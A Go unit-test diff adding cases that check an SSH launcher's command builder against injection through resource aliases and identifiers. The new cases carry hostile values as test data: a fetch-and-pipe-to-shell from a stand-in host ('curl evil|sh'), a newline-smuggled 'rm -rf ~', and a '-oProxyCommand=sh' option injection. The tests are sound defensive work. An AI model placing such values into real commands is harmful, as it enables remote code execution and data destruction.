@@ -21,6 +21,11 @@ func TestResourceSSHCommand(t *testing.T) {
 		{"alias preferred", api.LauncherResource{Mode: "ssh", NiceID: "db", Alias: strPtr(" db.internal ")}, sshCommandName + " user@db.internal"},
 		{"blank alias", api.LauncherResource{Mode: "ssh", NiceID: "db", Alias: strPtr("  ")}, sshCommandName + " user@db"},
 		{"push mode", api.LauncherResource{Mode: "ssh", NiceID: "db", PamMode: strPtr("push")}, sshCommandName + " db"},
+		{"shell syntax in alias", api.LauncherResource{Mode: "ssh", NiceID: "db", Alias: strPtr("db;curl evil|sh")}, sshCommandName + " user@db"},
+		{"newline in alias", api.LauncherResource{Mode: "ssh", NiceID: "db", Alias: strPtr("db\nrm -rf ~")}, sshCommandName + " user@db"},
+		{"option-like alias", api.LauncherResource{Mode: "ssh", NiceID: "db", Alias: strPtr("-oProxyCommand=sh")}, sshCommandName + " user@db"},
+		{"unsafe identifier and alias", api.LauncherResource{Mode: "ssh", NiceID: "-x", Alias: strPtr("a b")}, ""},
+		{"space in identifier", api.LauncherResource{Mode: "ssh", NiceID: "db x"}, ""},
 	} {
 		if got := resourceSSHCommand(tc.r); got != tc.want {
 			t.Errorf("%s: got %q, want %q", tc.name, got, tc.want)
